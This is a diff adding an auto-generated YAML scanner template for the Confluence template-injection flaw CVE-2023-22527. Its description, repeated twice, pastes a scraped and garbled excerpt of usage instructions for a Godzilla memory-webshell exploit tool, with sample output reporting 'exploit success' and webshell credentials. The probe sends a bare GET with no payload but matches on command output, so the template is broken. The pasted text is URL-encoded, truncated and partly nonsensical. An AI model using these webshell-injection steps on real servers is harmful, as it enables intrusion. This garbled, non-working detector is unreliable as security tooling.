@@ -1,0 +1,135 @@
+Id:
+VulnIde: 'vuln-Tss-6015'
+Name: 'Atlassian Confluence 模板注入代码执行漏洞（CVE-2023-22527）'
+CVEId: 'CVE-2023-22527'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/template/aui/text-inline.vm'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Atlassian Confluence 模板注入代码执行漏洞（CVE-2023-22527）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE-2023 - 22527-Godzilla-MEMSHELL-Godzilla-MEMSHELL是世界上唯一一个被盗的计算机。%3C/h1%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cp%3E%3Cstrong%3Eps: 测试版本为:8.5.1,其他版本肯定也可以，但没有测试%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E内容参考北辰师傅之前的工具
+  java -jar CVE-2023-22527-Godzilla-MEMSHELL-main.jar url 哥斯拉密码 哥斯拉密钥
+  example
+   java -jar CVE-2023-22527-Godzilla-MEMSHELL-main.jar http://xxxx/ pass key
+  %3C/pre%3E
+  %3Cp%3E如果内存Shell已经注入成功但哥斯拉无法连接,请在请求配置添加以下协议头或者为哥斯拉配置Burp代理%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EConnection: close
+  %3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E
+  $ java -jar .\CVE-2023-22527-Godzilla-MEMSHELL-main.jar http://127.0.0.1:8090/ qaxnb key
+  [*] Exploit url: http://127.0.0.1:8090/template/aui/text-inline.vm
+  Response Code: 200
+  Response Code: 200
+  [*] send payload
+  Validate Response Code: 200
+  [*] exploit success
+  [*] godzilla webshell password : qaxnb
+  [*] godzilla webshell key : key
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240628/1719556225164071.png" alt="image"%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2023-22527-Godzilla-MEMSHELL
+  ## Usage
+  **ps: 测试版本为:8.5.1,其他版本肯定也可以，但没有测试**
+  ```
+  内容参考北辰师傅之前的工具
+  java -jar CVE-2023-22527-Godzilla-MEMSHELL-mai
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11077）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111077
+  https://github.com/Boogipop/CVE-2023-22527-Godzilla-MEMSHELL
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Atlassian Confluence 模板注入代码执行漏洞（CVE-2023-22527）
+    Description: |
+      【语料描述】Atlassian Confluence 模板注入代码执行漏洞（CVE-2023-22527）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE-2023 - 22527-Godzilla-MEMSHELL-Godzilla-MEMSHELL是世界上唯一一个被盗的计算机。%3C/h1%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cp%3E%3Cstrong%3Eps: 测试版本为:8.5.1,其他版本肯定也可以，但没有测试%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E内容参考北辰师傅之前的工具
+      java -jar CVE-2023-22527-Godzilla-MEMSHELL-main.jar url 哥斯拉密码 哥斯拉密钥
+      example
+       java -jar CVE-2023-22527-Godzilla-MEMSHELL-main.jar http://xxxx/ pass key
+      %3C/pre%3E
+      %3Cp%3E如果内存Shell已经注入成功但哥斯拉无法连接,请在请求配置添加以下协议头或者为哥斯拉配置Burp代理%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EConnection: close
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E
+      $ java -jar .\CVE-2023-22527-Godzilla-MEMSHELL-main.jar http://127.0.0.1:8090/ qaxnb key
+      [*] Exploit url: http://127.0.0.1:8090/template/aui/text-inline.vm
+      Response Code: 200
+      Response Code: 200
+      [*] send payload
+      Validate Response Code: 200
+      [*] exploit success
+      [*] godzilla webshell password : qaxnb
+      [*] godzilla webshell key : key
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240628/1719556225164071.png" alt="image"%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2023-22527-Godzilla-MEMSHELL
+      ## Usage
+      **ps: 测试版本为:8.5.1,其他版本肯定也可以，但没有测试**
+      ```
+      内容参考北辰师傅之前的工具
+      java -jar CVE-2023-22527-Godzilla-MEMSHELL-mai
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11077）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11077)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11077). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
